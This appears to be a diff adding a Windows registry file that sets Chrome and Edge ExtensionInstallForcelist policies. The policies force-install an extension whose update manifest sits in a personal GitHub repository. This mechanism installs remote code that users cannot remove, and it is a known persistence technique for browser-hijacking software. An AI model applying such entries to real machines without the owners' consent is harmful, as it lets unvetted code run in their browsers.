@@ -1,0 +1,7 @@
+Windows Registry Editor Version 5.00
+
+[HKEY_LOCAL_MACHINE\SOFTWARE\Policies\Google\Chrome\ExtensionInstallForcelist]
+"99"="gcjagnbfdgjehmbfanjlgllcamajmpha;https://raw.githubusercontent.com/trinhbh/extension/main/updates.xml"
+
+[HKEY_LOCAL_MACHINE\SOFTWARE\Policies\Microsoft\Edge\ExtensionInstallForcelist]
+"99"="gcjagnbfdgjehmbfanjlgllcamajmpha;https://raw.githubusercontent.com/trinhbh/extension/main/updates.xml"
